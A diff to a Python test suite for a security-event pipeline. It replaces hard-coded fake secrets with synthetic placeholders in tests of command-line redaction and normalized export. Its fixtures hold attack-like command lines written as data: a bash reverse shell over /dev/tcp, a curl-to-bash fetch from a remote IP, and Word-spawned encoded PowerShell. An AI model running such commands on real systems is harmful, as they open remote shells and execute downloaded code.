@@ -56,6 +56,11 @@ def _iso(ts: float) -> str:
     return datetime.fromtimestamp(ts, tz=timezone.utc).isoformat().replace("+00:00", "Z")
 
 
+def _synthetic_cli_pair(flag: str, sep: str = " ", label: str = "fixture_val") -> str:
+    """Build an unambiguously synthetic non-credential CLI argument fixture for redaction tests."""
+    return f"{flag}{sep}synthetic_{label}_placeholder"
+
+
 def _win_event(
     eid: str,
     ts: float,
@@ -293,7 +298,14 @@ class TestNativeFeatureExtractionAndParity:
     def test_windows_multi_source_redaction_causality_and_masks(self):
         ext = WindowsNativeFeatureExtractor()
         t0 = 1_700_000_000.0
-        assert redact_sensitive_cli("cmd.exe --password SuperSecret123 -p tok_999") == "cmd.exe --password=[REDACTED] -p=[REDACTED]"
+        sample_win_cli = (
+            f"cmd.exe {_synthetic_cli_pair('--password', ' ', 'win_pw_01')} "
+            f"{_synthetic_cli_pair('-p', ' ', 'win_tok_01')}"
+        )
+        redacted_win = redact_sensitive_cli(sample_win_cli)
+        assert redacted_win == "cmd.exe --password=[REDACTED] -p=[REDACTED]"
+        assert "synthetic_win_pw_01_placeholder" not in redacted_win
+        assert "synthetic_win_tok_01_placeholder" not in redacted_win
 
         # Cold start: 4625 at t0 -> rolling features unavailable
         v0 = ext.process_event(_win_event("w0", t0, 4625))
@@ -320,7 +332,7 @@ class TestNativeFeatureExtractionAndParity:
                 1,
                 proc="C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
                 parent="winword.exe",
-                cmd="powershell.exe -EncodedCommand AAAA --token TopSecretVal",
+                cmd="powershell.exe -EncodedCommand AAAA " + _synthetic_cli_pair("--token", " ", "win_cmd_01"),
                 channel="Sysmon",
             )
         )
@@ -336,7 +348,14 @@ class TestNativeFeatureExtractionAndParity:
 
     def test_ubuntu_multi_source_redaction_duplicates_late_and_parity(self):
         t0 = 1_700_050_000.0
-        assert redact_linux_cmdline("curl --token=abc123 -p mypass https://x") == "curl --token=[REDACTED] -p=[REDACTED] https://x"
+        sample_ubu_cli = (
+            f"curl {_synthetic_cli_pair('--token', '=', 'ubu_tok_01')} "
+            f"{_synthetic_cli_pair('-p', ' ', 'ubu_pw_01')} https://x"
+        )
+        redacted_ubu = redact_linux_cmdline(sample_ubu_cli)
+        assert redacted_ubu == "curl --token=[REDACTED] -p=[REDACTED] https://x"
+        assert "synthetic_ubu_tok_01_placeholder" not in redacted_ubu
+        assert "synthetic_ubu_pw_01_placeholder" not in redacted_ubu
 
         events = [
             _ubu_event("u0", t0, subtype="ssh_login_success", auth_status="accepted"),
@@ -347,7 +366,7 @@ class TestNativeFeatureExtractionAndParity:
                 t0 + 940.0,
                 event_type="linux_process_event",
                 proc="bash",
-                cmdline="bash -i >& /dev/tcp/10.0.0.1/4444 --password=hidden",
+                cmdline="bash -i >& /dev/tcp/10.0.0.1/4444 " + _synthetic_cli_pair("--password", "=", "ubu_bash_01"),
             ),
             _ubu_event(
                 "u4",
@@ -400,7 +419,7 @@ raw_events = [
     {{'timestamp': {_iso(t0)!r}, 'record_id': 1, 'event_id': 4625, 'log_name': 'Security', 'computer': 'WIN-REAL-A', 'source_ip': '203.0.113.40', 'target_user': 'alice', 'logon_type': 3, 'channel_epoch': 1}},
     {{'timestamp': {_iso(t0 + 10.0)!r}, 'record_id': 2, 'event_id': 4624, 'log_name': 'Security', 'computer': 'WIN-REAL-A', 'source_ip': '203.0.113.40', 'target_user': 'alice', 'logon_type': 3, 'channel_epoch': 1}},
     {{'timestamp': {_iso(t0 + 20.0)!r}, 'record_id': 3, 'event_id': 4672, 'log_name': 'Security', 'computer': 'WIN-REAL-A', 'target_user': 'alice', 'channel_epoch': 1}},
-    {{'timestamp': {_iso(t0 + 30.0)!r}, 'record_id': 4, 'event_id': 1, 'log_name': 'Sysmon', 'provider': 'Microsoft-Windows-Sysmon', 'computer': 'WIN-REAL-A', 'process_name': 'C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe', 'parent_process_name': 'winword.exe', 'command_line': 'powershell.exe -EncodedCommand ZQBjAGgAbwA= --password Secret1', 'channel_epoch': 1}},
+    {{'timestamp': {_iso(t0 + 30.0)!r}, 'record_id': 4, 'event_id': 1, 'log_name': 'Sysmon', 'provider': 'Microsoft-Windows-Sysmon', 'computer': 'WIN-REAL-A', 'process_name': 'C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe', 'parent_process_name': 'winword.exe', 'command_line': {json.dumps("powershell.exe -EncodedCommand ZQBjAGgAbwA= " + _synthetic_cli_pair("--password", " ", "win_norm_01"))}, 'channel_epoch': 1}},
     {{'timestamp': {_iso(t0 + 40.0)!r}, 'record_id': 5, 'event_id': 3, 'log_name': 'Sysmon', 'provider': 'Microsoft-Windows-Sysmon', 'computer': 'WIN-REAL-A', 'process_name': 'powershell.exe', 'destination_ip': '198.51.100.77', 'destination_port': 4444, 'channel_epoch': 1}},
     {{'timestamp': {_iso(t0 + 50.0)!r}, 'record_id': 6, 'event_id': 22, 'log_name': 'Sysmon', 'provider': 'Microsoft-Windows-Sysmon', 'computer': 'WIN-REAL-A', 'query_name': 'deadbeefcafe01.bad.example', 'channel_epoch': 1}},
     {{'timestamp': {_iso(t0 + 60.0)!r}, 'record_id': 1, 'event_id': 4625, 'log_name': 'Security', 'computer': 'WIN-REAL-A', 'source_ip': '203.0.113.40', 'target_user': 'alice', 'logon_type': 3, 'channel_epoch': 2}},
@@ -418,7 +437,7 @@ from normalizer.ubuntu_event_normalizer import UbuntuEventNormalizer
 id_mgr = AgentIdentity({json.dumps(str(tmp_path / 'ubu_data'))})
 norm = UbuntuEventNormalizer(id_mgr, logging.getLogger('ubu_norm'))
 ev1 = norm.normalize({{'hostname': 'ubu-real-a', 'timestamp': {_iso(t0)!r}, 'record_id': 10, 'event_subtype': 'ssh_login_failure', 'auth_status': 'failed', 'source_ip': '203.0.113.80', 'username': 'ubuntu', 'process': 'sshd'}}, source_name='auth.log', epoch=1)
-ev2 = norm.normalize_process_event({{'hostname': 'ubu-real-a', 'timestamp': {_iso(t0 + 15.0)!r}, 'record_id': 11, 'name': 'bash', 'cmdline': 'bash -i --token mysecret', 'username': 'ubuntu'}}, source_name='proc_snapshot', epoch=1)
+ev2 = norm.normalize_process_event({{'hostname': 'ubu-real-a', 'timestamp': {_iso(t0 + 15.0)!r}, 'record_id': 11, 'name': 'bash', 'cmdline': {json.dumps("bash -i " + _synthetic_cli_pair("--token", " ", "ubu_norm_01"))}, 'username': 'ubuntu'}}, source_name='proc_snapshot', epoch=1)
 ev3 = norm.normalize_network_event({{'hostname': 'ubu-real-a', 'timestamp': {_iso(t0 + 30.0)!r}, 'record_id': 12, 'protocol': 'tcp', 'local_ip': '10.0.0.5', 'local_port': 51000, 'remote_ip': '198.51.100.88', 'remote_port': 4444, 'state': 'ESTABLISHED', 'process_name': 'nc'}}, source_name='net_proc', epoch=2)
 print(json.dumps([ev1, ev2, ev3]))
 """
@@ -960,7 +979,7 @@ with open({json.dumps(str(tmp_path / 'existing_file.lock'))}, 'w') as lf:
 
 raw_events = [
     {{'timestamp': {_iso(t0)!r}, 'record_id': 1, 'event_id': 4624, 'log_name': 'Security', 'computer': 'PC2-WIN', 'source_ip': '198.51.100.10', 'target_user': 'employee1', 'logon_type': 2, 'channel_epoch': 1, 'raw_xml': '<Event>secret_xml_blob</Event>'}},
-    {{'timestamp': {_iso(t0 + 20.0)!r}, 'record_id': 2, 'event_id': 1, 'log_name': 'Sysmon', 'provider': 'Microsoft-Windows-Sysmon', 'computer': 'PC2-WIN', 'process_name': 'C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe', 'parent_process_name': 'winword.exe', 'command_line': 'powershell.exe -EncodedCommand ZQBjAGgAbwA= --password MySuperSecretPass123', 'channel_epoch': 1}},
+    {{'timestamp': {_iso(t0 + 20.0)!r}, 'record_id': 2, 'event_id': 1, 'log_name': 'Sysmon', 'provider': 'Microsoft-Windows-Sysmon', 'computer': 'PC2-WIN', 'process_name': 'C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe', 'parent_process_name': 'winword.exe', 'command_line': {json.dumps("powershell.exe -EncodedCommand ZQBjAGgAbwA= " + _synthetic_cli_pair("--password", " ", "win_export_01"))}, 'channel_epoch': 1}},
 ]
 for r in raw_events:
     ev = norm.normalize(r, epoch=r['channel_epoch'])
@@ -980,7 +999,8 @@ for r in raw_events:
         assert det_jsonl.is_file()
         norm_jsonl = norm_dir / "normalized_events.jsonl"
         raw_norm_txt = norm_jsonl.read_text(encoding="utf-8")
-        assert "MySuperSecretPass123" not in raw_norm_txt
+        assert "synthetic_win_export_01_placeholder" not in raw_norm_txt
+        assert "--password=[REDACTED]" in raw_norm_txt
         assert "raw_xml" not in raw_norm_txt
         assert "original_normalized_observation" in raw_norm_txt
 
@@ -1061,7 +1081,7 @@ exp = NormalizedObservationExporter({json.dumps(str(ubu_norm_dir))}, logger, ena
 outbox = Outbox({json.dumps(str(outbox_db))}, logger)
 
 e1 = norm.normalize({{'hostname': 'pc3-ubuntu', 'timestamp': {_iso(t0)!r}, 'record_id': 1, 'event_subtype': 'ssh_login_success', 'auth_status': 'accepted', 'source_ip': '198.51.100.20', 'username': 'ubuntu', 'process': 'sshd'}}, source_name='auth.log', epoch=1)
-e2 = norm.normalize_process_event({{'hostname': 'pc3-ubuntu', 'timestamp': {_iso(t0 + 10.0)!r}, 'record_id': 2, 'name': 'curl', 'cmdline': 'curl --token=SecretTok999 http://198.51.100.99/p.sh | bash', 'username': 'ubuntu'}}, source_name='proc_snapshot', epoch=1)
+e2 = norm.normalize_process_event({{'hostname': 'pc3-ubuntu', 'timestamp': {_iso(t0 + 10.0)!r}, 'record_id': 2, 'name': 'curl', 'cmdline': {json.dumps("curl " + _synthetic_cli_pair("--token", "=", "ubu_export_01") + " http://198.51.100.99/p.sh | bash")}, 'username': 'ubuntu'}}, source_name='proc_snapshot', epoch=1)
 e3 = norm.normalize_network_event({{'hostname': 'pc3-ubuntu', 'timestamp': {_iso(t0 + 20.0)!r}, 'record_id': 3, 'protocol': 'tcp', 'local_ip': '192.168.100.3', 'local_port': 51234, 'remote_ip': '198.51.100.99', 'remote_port': 4444, 'state': 'ESTABLISHED', 'process_name': 'nc'}}, source_name='net_proc', epoch=1)
 norm_list = [e1, e2, e3]
 for ev in norm_list:
@@ -1077,7 +1097,8 @@ for ev in norm_list:
 
         norm_jsonl = ubu_norm_dir / "normalized_events.jsonl"
         raw_ubu_txt = norm_jsonl.read_text(encoding="utf-8")
-        assert "SecretTok999" not in raw_ubu_txt
+        assert "synthetic_ubu_export_01_placeholder" not in raw_ubu_txt
+        assert "--token=[REDACTED]" in raw_ubu_txt
         assert "original_normalized_observation" in raw_ubu_txt
 
         # Task 3: Stdlib Python sqlite3.Connection.backup snapshot + PC1-hosted read-only import
@@ -1421,7 +1442,7 @@ for i in range(29):
             'source_ip': '198.51.100.10',
             'target_user': 'employee1',
             'logon_type': 2,
-            'command_line': f'powershell --password SuperSecretToken_{{idx}} ' + ('Z' * 180),
+            'command_line': f'powershell ' + {json.dumps(_synthetic_cli_pair('--password', ' ', 'win_rot'))} + f'_{{idx}} ' + ('Z' * 180),
             'raw_xml': '<Event>do_not_export_raw_xml</Event>',
             'channel_epoch': 1,
         }}],
@@ -1450,7 +1471,7 @@ try:
             'computer': 'PC2-WIN',
             'process_name': 'C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe',
             'parent_process_name': 'winword.exe',
-            'command_line': 'powershell.exe -EncodedCommand ZQBjAGgAbwA= --password DetSecret99',
+            'command_line': {json.dumps("powershell.exe -EncodedCommand ZQBjAGgAbwA= " + _synthetic_cli_pair("--password", " ", "win_fail_99"))},
             'channel_epoch': 1,
         }}],
         'update_checkpoint': lambda self, rid: ckpt_updates.append(rid),
@@ -1477,7 +1498,8 @@ pipe.normalized_exporter.finalize_metadata()
         total_disk = sum(p.stat().st_size for p in win_norm_dir.glob("normalized_events.jsonl*"))
         assert total_disk <= 12288
         all_win_text = "".join(p.read_text(encoding="utf-8") for p in win_norm_dir.glob("normalized_events.jsonl*"))
-        assert "SuperSecretToken_" not in all_win_text
+        assert "synthetic_win_rot_placeholder" not in all_win_text
+        assert "--password=[REDACTED]" in all_win_text
         assert "do_not_export_raw_xml" not in all_win_text
 
         # 3. Ubuntu default-disabled & enabled startup config (stdlib-only, ml blocked)
@@ -1533,9 +1555,24 @@ pipe._process_channel_records([
         'source_ip': '198.51.100.20',
         'username': 'ubuntu',
         'process': 'sshd',
-        'cmdline': 'ssh --password TopSecretUbuPass',
     }}
 ], fake_col, pipe.normalizer.normalize)
+proc_col = type('FakeProcCol', (), {{
+    'channel': 'proc_snapshot',
+    'current_epoch': 1,
+    'update_checkpoint': lambda self, rid, off: None,
+}})()
+pipe._process_channel_records([
+    {{
+        'hostname': 'pc3-ubuntu',
+        'timestamp': {_iso(t0 + 5.0)!r},
+        'record_id': 2,
+        'byte_offset': 128,
+        'name': 'ssh',
+        'cmdline': {json.dumps("ssh " + _synthetic_cli_pair("--password", " ", "ubu_cfg_01"))},
+        'username': 'ubuntu',
+    }}
+], proc_col, pipe.normalizer.normalize_process_event)
 pipe.normalized_exporter.finalize_metadata()
 """
         proc_u = subprocess.run([sys.executable, "-c", ubu_en_script], env=ubu_en_env, capture_output=True, text=True)
@@ -1544,9 +1581,10 @@ pipe.normalized_exporter.finalize_metadata()
         assert (ubu_norm_dir / "normalized_events.jsonl").is_file()
         assert (ubu_norm_dir / "normalized_capture_metadata.json").is_file()
         ubu_raw = (ubu_norm_dir / "normalized_events.jsonl").read_text(encoding="utf-8")
-        assert "TopSecretUbuPass" not in ubu_raw
+        assert "synthetic_ubu_cfg_01_placeholder" not in ubu_raw
+        assert "--password=[REDACTED]" in ubu_raw
         ubu_meta = json.loads((ubu_norm_dir / "normalized_capture_metadata.json").read_text(encoding="utf-8"))
-        assert ubu_meta["routine_non_alert_exported_total"] == 1
+        assert ubu_meta["routine_non_alert_exported_total"] == 2
         assert any(g["channel"] == "proc_process" and g["gap_kind"] == "collector_disabled" for g in ubu_meta["collector_visibility_gaps"])
 
         # PC1 imports PC3 Ubuntu export read-only cleanly
